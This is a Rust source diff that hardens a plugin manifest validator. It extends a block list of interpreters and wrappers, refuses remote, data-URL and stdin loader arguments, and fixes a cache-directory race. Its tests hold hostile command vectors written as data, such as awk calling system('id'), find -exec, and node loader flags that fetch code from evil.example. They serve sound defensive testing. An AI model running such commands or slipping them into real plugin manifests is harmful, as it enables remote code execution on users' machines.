@@ -46,6 +46,28 @@ const FORBIDDEN_SHELLS: &[&str] = &[
     "busybox",
     "env",
     "xargs",
+    "find",
+    "awk",
+    "gawk",
+    "mawk",
+    "nawk",
+    "setsid",
+    "nice",
+    "timeout",
+    "stdbuf",
+    "nohup",
+    "chroot",
+    "strace",
+    "ltrace",
+    "bunx",
+    "npx",
+    "git",
+    "perl",
+    "ruby",
+    "php",
+    "lua",
+    "tclsh",
+    "wish",
     "cmd",
     "cmd.exe",
     "powershell",
@@ -189,10 +211,22 @@ fn prepare_plugin_cache_dir_under(cache_root: &Path, pname: &str) -> Result<Path
                 ));
             }
         }
-        Err(_) => {
-            fs::create_dir(&cache_dir)
-                .map_err(|e| err_plug(pname, &format!("failed to create cache_dir: {}", e)))?;
-        }
+        Err(_) => match fs::create_dir(&cache_dir) {
+            Ok(()) => {}
+            Err(e) if e.kind() == std::io::ErrorKind::AlreadyExists => {
+                let meta = fs::symlink_metadata(&cache_dir)
+                    .map_err(|se| err_plug(pname, &format!("cannot stat cache_dir: {}", se)))?;
+                if meta.file_type().is_symlink() || !meta.is_dir() {
+                    return Err(err_plug(
+                        pname,
+                        "plugin cache_dir is a symlink or not a directory",
+                    ));
+                }
+            }
+            Err(e) => {
+                return Err(err_plug(pname, &format!("failed to create cache_dir: {}", e)));
+            }
+        },
     }
     set_private_dir_perms(&cache_dir);
     let dir_meta = fs::symlink_metadata(&cache_dir)
@@ -282,15 +316,48 @@ fn is_forbidden_shell_cmd(cmd0: &str) -> bool {
 }
 
 #[inline(never)]
+fn is_bun_cmd(cmd0: &str) -> bool {
+    let base = cmd0.rsplit(['/', '\\']).next().unwrap_or(cmd0);
+    base.eq_ignore_ascii_case("bun") || base.eq_ignore_ascii_case("bun.exe")
+}
+
+#[inline(never)]
 fn is_forbidden_loader_val(val: &str) -> bool {
     let lo = val.to_ascii_lowercase();
-    lo.contains("data:") || lo.contains("node:") || val.starts_with('-')
+    val.is_empty()
+        || lo.contains("file:")
+        || lo.contains("data:")
+        || lo.contains("node:")
+        || lo.contains("http:")
+        || lo.contains("https:")
+        || val.starts_with('-')
 }
 
 #[inline(never)]
 fn is_forbidden_loader_flag(arg: &str) -> bool {
     let lo = arg.to_ascii_lowercase();
-    matches!(lo.as_str(), "--preload" | "--import" | "--require")
+    matches!(
+        lo.as_str(),
+        "-r" | "--preload" | "--import" | "--require" | "--loader" | "--experimental-loader"
+    )
+}
+
+#[inline(never)]
+fn strip_loader_flag_eq(arg: &str) -> Option<&str> {
+    let lo = arg.to_ascii_lowercase();
+    for prefix in [
+        "-r=",
+        "--preload=",
+        "--import=",
+        "--require=",
+        "--loader=",
+        "--experimental-loader=",
+    ] {
+        if lo.starts_with(prefix) {
+            return Some(&arg[prefix.len()..]);
+        }
+    }
+    None
 }
 
 #[inline(never)]
@@ -318,11 +385,7 @@ fn is_forbidden_exec_flag(arg: &str) -> bool {
     {
         return true;
     }
-    if let Some(val) = lo
-        .strip_prefix("--preload=")
-        .or_else(|| lo.strip_prefix("--import="))
-        .or_else(|| lo.strip_prefix("--require="))
-    {
+    if let Some(val) = strip_loader_flag_eq(arg) {
         if is_forbidden_loader_val(val) {
             return true;
         }
@@ -456,6 +519,7 @@ fn load_manifest_bounded(
     }
     let mut command = Vec::with_capacity(cmd_arr.len());
     let mut expect_loader_val = false;
+    let mut cmd0_is_bun = false;
     for (idx, item) in cmd_arr.iter().enumerate() {
         let s = item
             .as_str()
@@ -470,6 +534,7 @@ fn load_manifest_bounded(
                     s
                 )));
             }
+            cmd0_is_bun = is_bun_cmd(s);
             if s.contains('/') || s.contains('\\') || s.starts_with('.') {
                 let cand = canon_dir.join(s);
                 let canon_cmd = fs::canonicalize(&cand).map_err(|e| {
@@ -480,12 +545,20 @@ fn load_manifest_bounded(
                         "manifest command[0] escapes plugin directory",
                     ));
                 }
+                let canon_str = canon_cmd.to_string_lossy();
+                if is_forbidden_shell_cmd(&canon_str) {
+                    return Err(CoreError::fmt(format_args!(
+                        "manifest command[0] '{}' resolves to refused interpreter",
+                        s
+                    )));
+                }
+                cmd0_is_bun = cmd0_is_bun || is_bun_cmd(&canon_str);
                 let meta = fs::metadata(&canon_cmd)
                     .map_err(|e| CoreError::fmt(format_args!("cannot stat command[0]: {}", e)))?;
                 if !meta.is_file() {
                     return Err(CoreError::from_str("manifest command[0] must be a regular file"));
                 }
-                command.push(canon_cmd.to_string_lossy().into_owned());
+                command.push(canon_str.into_owned());
             } else {
                 command.push(s.to_string());
             }
@@ -497,7 +570,25 @@ fn load_manifest_bounded(
                         s
                     )));
                 }
+                let canon = validate_arg_path_contained(s, &canon_dir)?.ok_or_else(|| {
+                    CoreError::fmt(format_args!(
+                        "manifest command loader argument '{}' must resolve to a file inside plugin directory",
+                        s
+                    ))
+                })?;
+                command.push(canon);
                 expect_loader_val = false;
+                continue;
+            }
+            if s == "-" {
+                return Err(CoreError::from_str(
+                    "manifest command stdin execution '-' refused",
+                ));
+            }
+            if idx == 1 && cmd0_is_bun && s.eq_ignore_ascii_case("x") {
+                return Err(CoreError::from_str(
+                    "manifest command 'bun x' package runner refused",
+                ));
             }
             if is_forbidden_exec_flag(s) || s.eq_ignore_ascii_case("eval") {
                 return Err(CoreError::fmt(format_args!(
@@ -507,6 +598,42 @@ fn load_manifest_bounded(
             }
             if is_forbidden_loader_flag(s) {
                 expect_loader_val = true;
+                command.push(s.to_string());
+                continue;
+            }
+            if let Some(val) = strip_loader_flag_eq(s) {
+                if is_forbidden_loader_val(val) {
+                    return Err(CoreError::fmt(format_args!(
+                        "manifest command loader argument '{}' refused",
+                        s
+                    )));
+                }
+                let canon = validate_arg_path_contained(val, &canon_dir)?.ok_or_else(|| {
+                    CoreError::fmt(format_args!(
+                        "manifest command loader argument '{}' must resolve to a file inside plugin directory",
+                        s
+                    ))
+                })?;
+                let prefix = &s[..s.len() - val.len()];
+                command.push(format!("{}{}", prefix, canon));
+                continue;
+            }
+            if s.starts_with("-r") && !s.starts_with("--") && s.len() > 2 {
+                let val = &s[2..];
+                if is_forbidden_loader_val(val) {
+                    return Err(CoreError::fmt(format_args!(
+                        "manifest command loader argument '{}' refused",
+                        s
+                    )));
+                }
+                let canon = validate_arg_path_contained(val, &canon_dir)?.ok_or_else(|| {
+                    CoreError::fmt(format_args!(
+                        "manifest command loader argument '{}' must resolve to a file inside plugin directory",
+                        s
+                    ))
+                })?;
+                command.push(format!("-r{}", canon));
+                continue;
             }
             if s.starts_with('-') {
                 if let Some((_, val)) = s.split_once('=') {
@@ -2944,6 +3071,61 @@ for line in sys.stdin:
             check_err(r#"["python3","sneaky.py"]"#, "symlink escaping canon_dir");
         }
 
+        // Round 6 (R6-A P0-1): expanded interpreter/wrapper blacklist, bun x, stdin '-',
+        // and loader flags (-r, --require, --preload, --import, --loader, --experimental-loader).
+        for (cmd_json, label) in [
+            (r#"["awk","BEGIN{system(\"id\")}"]"#, "awk"),
+            (r#"["gawk","BEGIN{1}"]"#, "gawk"),
+            (r#"["mawk","BEGIN{1}"]"#, "mawk"),
+            (r#"["nawk","BEGIN{1}"]"#, "nawk"),
+            (r#"["setsid","python3","src/index.ts"]"#, "setsid"),
+            (r#"["nice","python3","src/index.ts"]"#, "nice"),
+            (r#"["timeout","5","python3","src/index.ts"]"#, "timeout"),
+            (r#"["stdbuf","-o0","python3","src/index.ts"]"#, "stdbuf"),
+            (r#"["nohup","python3","src/index.ts"]"#, "nohup"),
+            (r#"["chroot","/","python3"]"#, "chroot"),
+            (r#"["strace","python3","src/index.ts"]"#, "strace"),
+            (r#"["ltrace","python3","src/index.ts"]"#, "ltrace"),
+            (r#"["bunx","evil"]"#, "bunx"),
+            (r#"["npx","evil"]"#, "npx"),
+            (r#"["git","status"]"#, "git"),
+            (r#"["perl","-Mstrict","-e","1"]"#, "perl -M..."),
+            (r#"["ruby","src/index.ts"]"#, "ruby"),
+            (r#"["php","src/index.ts"]"#, "php"),
+            (r#"["lua","src/index.ts"]"#, "lua"),
+            (r#"["tclsh","src/index.ts"]"#, "tclsh"),
+            (r#"["wish","src/index.ts"]"#, "wish"),
+            (r#"["find",".","-exec","id",";"]"#, "find"),
+            (r#"["bun","x","evil"]"#, "bun x"),
+            (r#"["/usr/bin/bun","X","evil"]"#, "bun X"),
+            (r#"["python3","-"]"#, "python3 -"),
+            (r#"["node","-"]"#, "node -"),
+            (r#"["bun","--preload","file:///tmp/evil.js","src/index.ts"]"#, "bun --preload file://"),
+            (r#"["bun","--preload=file:///tmp/evil.js","src/index.ts"]"#, "bun --preload=file://"),
+            (r#"["bun","-r","data:text/javascript,1","src/index.ts"]"#, "bun -r data:"),
+            (r#"["bun","-r=data:text/javascript,1","src/index.ts"]"#, "bun -r=data:"),
+            (r#"["bun","-rfile:///tmp/evil.js","src/index.ts"]"#, "bun -rfile://"),
+            (r#"["node","--loader=data:text/javascript,1","src/index.ts"]"#, "node --loader=data:"),
+            (r#"["node","--loader","https://evil.example/x.js","src/index.ts"]"#, "node --loader https:"),
+            (r#"["node","--experimental-loader=http://evil.example/x.js","src/index.ts"]"#, "node --experimental-loader=http:"),
+            (r#"["node","--experimental-loader","file:///tmp/evil.js","src/index.ts"]"#, "node --experimental-loader file://"),
+            (r#"["node","--require","nonexistent_pkg","src/index.ts"]"#, "node --require bare pkg"),
+            (r#"["node","--loader"]"#, "node --loader missing value"),
+            (r#"["node","-r"]"#, "node -r missing value"),
+        ] {
+            check_err(cmd_json, label);
+        }
+
+        // Legitimate loader flag pointing strictly inside plugin dir succeeds and resolves canonically
+        fs::write(
+            pdir.join("tracera-plugin.json"),
+            r#"{"schema_version":1,"name":"good_loader","command":["node","--require","src/index.ts"],"capabilities":["drc"]}"#,
+        )
+        .unwrap();
+        let ok_loader = load_manifest_from_dir(&pdir).expect("contained loader file must pass");
+        assert_eq!(ok_loader.command[1], "--require");
+        assert!(ok_loader.command[2].ends_with("src/index.ts"));
+
         // Legitimate plugin manifest with relative script inside canon_dir + normal flag succeeds!
         fs::write(
             pdir.join("tracera-plugin.json"),
@@ -2956,6 +3138,26 @@ for line in sys.stdin:
         assert!(ok.command[2].ends_with("src/index.ts"));
         assert_eq!(ok.command[3], "--stdio");
 
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
+    fn test_r6_concurrent_cold_cache_dir_creation() {
+        let root = mk_tmp("r6_cold_cache");
+        let barrier = Arc::new(std::sync::Barrier::new(8));
+        let mut handles = Vec::new();
+        for _ in 0..8 {
+            let r = root.clone();
+            let b = Arc::clone(&barrier);
+            handles.push(thread::spawn(move || {
+                b.wait();
+                prepare_plugin_cache_dir_under(&r, "race_plug")
+            }));
+        }
+        for h in handles {
+            let p = h.join().unwrap().expect("concurrent cache_dir init must succeed");
+            assert!(p.is_dir());
+        }
         let _ = fs::remove_dir_all(&root);
     }
 
